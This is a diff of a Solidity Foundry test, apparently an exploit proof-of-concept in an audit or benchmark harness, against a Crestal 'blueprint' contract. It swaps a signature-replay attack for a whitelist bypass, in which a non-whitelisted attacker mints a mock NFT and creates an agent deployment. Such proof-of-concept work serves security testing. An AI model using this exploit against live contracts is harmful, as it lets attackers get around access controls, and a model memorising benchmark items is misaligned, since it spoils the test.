@@ -2,68 +2,59 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
+
+contract SimpleNFT_201_L07_r1 {
+    mapping(uint256 => address) public ownerOf;
+
+    function mint(address to, uint256 tokenId) external {
+        ownerOf[tokenId] = to;
+    }
+}
 
 contract Exploit_201_L07_r1 is ExhibitHarness {
-    uint256 constant VICTIM_PK = 0xA11CE;
-    uint256 constant TOKEN_ID_1 = 1;
-    uint256 constant TOKEN_ID_2 = 2;
-    bytes32 constant PROJECT_ID_1 = keccak256("project-1");
-    bytes32 constant PROJECT_ID_2 = keccak256("project-2");
-    string constant BASE64_1 = "base64-proposal-1";
-    string constant BASE64_2 = "base64-proposal-2";
-    string constant SERVER_URL = "app.crestal.network";
-
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
 
-        address victim = vm.addr(VICTIM_PK);
-        address attacker = address(0xBEEF);
-
-        _victim(victim);
+        address attacker = address(0xA11CE1);
         _attacker(attacker);
-        _protocol(address(blueprint));
 
-        _setupVictimAndFirstAgent(victim);
+        SimpleNFT_201_L07_r1 nft = new SimpleNFT_201_L07_r1();
+        blueprint.setNFTContractAddress(address(nft));
+        nft.mint(attacker, 1);
 
-        bytes memory sig = _signSecondProject();
-        bytes memory data = abi.encodeWithSignature(
-            "createAgentWithSigWithNFT(bytes32,string,address,string,bytes,uint256)",
-            PROJECT_ID_2,
-            BASE64_2,
+        string memory prop = "base64Proposal";
+        string memory url = "https://app.crestal.network";
+
+        // Non-whitelisted attacker creates a public project + deployment request.
+        bytes32 projectA = keccak256("projectA");
+        vm.prank(attacker);
+        blueprint.createProjectIDAndDeploymentRequest(projectA, prop, url);
+
+        // Bypass whitelist by creating an agent through the NFT path on a fresh project.
+        bytes32 projectB = keccak256("projectB");
+        bytes memory data = abi.encodeWithSelector(
+            bytes4(keccak256("createAgentWithNFT(bytes32,string,address,string,uint256)")),
+            projectB,
+            prop,
             address(0),
-            SERVER_URL,
-            sig,
-            TOKEN_ID_2
+            url,
+            uint256(1)
         );
 
-        vm.prank(attacker);
-        bool ok = _bypass("whitelistedUserSecondAgentViaSigReplay", address(blueprint), data);
+        vm.startPrank(attacker);
+        bool ok = _bypass("nonWhitelistedCreatesAgent", address(blueprint), data);
+        vm.stopPrank();
         assertTrue(ok, "bypass failed");
 
-        assertEq(uint256(blueprint.nftTokenIdMap(TOKEN_ID_2)), 2, "tokenId2 not consumed");
-        assertEq(uint256(blueprint.whitelistUsers(victim)), 2, "victim whitelist status not Pickup");
-    }
-
-    function _setupVictimAndFirstAgent(address victim) private {
-        MockERC721 nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        nft.mint(victim, TOKEN_ID_1);
-        nft.mint(victim, TOKEN_ID_2);
-        blueprint.addWhitelistAddress(victim);
-
-        vm.prank(victim);
-        blueprint.createAgentWithWhitelistUsers(
-            PROJECT_ID_1, BASE64_1, address(0), SERVER_URL, TOKEN_ID_1
+        bytes32 requestID = keccak256(
+            abi.encodePacked(block.timestamp, attacker, prop, block.chainid, projectB, uint256(0))
         );
 
-        assertEq(uint256(blueprint.whitelistUsers(victim)), 2, "first agent not created");
-    }
+        assertFalse(blueprint.isWhitelistUser(attacker), "attacker should not be whitelisted");
+        assertEq(blueprint.getLatestDeploymentRequestID(attacker), requestID, "agent request not recorded");
 
-    function _signSecondProject() private view returns (bytes memory) {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(PROJECT_ID_2, BASE64_2, SERVER_URL);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(VICTIM_PK, digest);
-        return abi.encodePacked(r, s, v);
+        (, , bytes32[] memory deploymentIds) = blueprint.getProjectInfo(projectB);
+        assertEq(deploymentIds.length, 1, "agent deployment not created");
+        assertEq(deploymentIds[0], requestID, "wrong deployment id");
     }
 }
